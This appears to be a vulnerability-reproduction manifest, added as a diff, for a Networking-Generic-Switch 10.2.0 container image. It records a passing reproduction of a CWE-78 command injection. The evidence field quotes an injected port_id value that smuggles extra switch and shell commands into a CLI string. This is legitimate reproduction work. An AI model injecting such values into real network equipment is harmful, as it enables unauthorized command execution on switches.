@@ -1,0 +1,42 @@
+{
+  "schema": 1,
+  "software": "Networking-Generic-Switch",
+  "version": "10.2.0",
+  "image": {
+    "tag": "networking-generic-switch:10.2.0-day029",
+    "digest": "sha256:3b17527100e3241138b955045059dfb4710531fd066df1ac90704b52cf4494a3",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 487385843,
+      "after_bytes": 261622625,
+      "methods": [
+        "multi-stage-build",
+        "python-slim-base",
+        "pip-no-cache-dir",
+        "builder-stage-prune-pip-setuptools",
+        "builder-stage-drop-pycache",
+        "builder-stage-drop-package-tests"
+      ],
+      "verified_digest": "sha256:3b17527100e3241138b955045059dfb4710531fd066df1ac90704b52cf4494a3"
+    },
+    "tar_sha256": "b7373b2c42a0f6346ed346da6dd131407ce31ac83f93d1a34c2aadb27f971b16",
+    "tar_bytes": 273873920
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-131919",
+      "verdict": "PASS",
+      "evidence": "NGS 10.2.0 认证绑定注入 port_id='swp1;net add vlan 777;id>/var/tmp/ngs_pwned_752a75157d590690;#' 被拼为 'net add interface swp1;net add vlan 777;id>/var/tmp/ngs_pwned_752a75157d590690;# bridge access 100' 经 netmiko 在 mock Cumulus shell 执行: net_cli 记录 net add vlan 777，OS `id` 写入 /var/tmp/ngs_pwned_752a75157d590690 (uid=1001, uid=1001(switchsim) gid=1001(ngssim) groups=1001(ngssim))；未认证 401/正常 swp1 无注入",
+      "verified_on": "sha256:3b17527100e3241138b955045059dfb4710531fd066df1ac90704b52cf4494a3",
+      "verified_at": "2026-12-27T02:34:48Z",
+      "nonce": "RV-f27f1f25f38e43d823f0d038",
+      "poc": "poc/cve-2026-131919.py",
+      "pcap": "evidence/CVE-2026-131919.pcap",
+      "pcap_sha256": "913f91290419a5db6801622c13712b9ecc97d984edef67a35351f07ffc3c4d98",
+      "pcap_packets": 68,
+      "title": "Networking-Generic-Switch 10.2.0 port_id 网络元数据未净化导致交换机命令注入（CWE-78）",
+      "report": "REPORT-CVE-2026-131919.md"
+    }
+  ]
+}
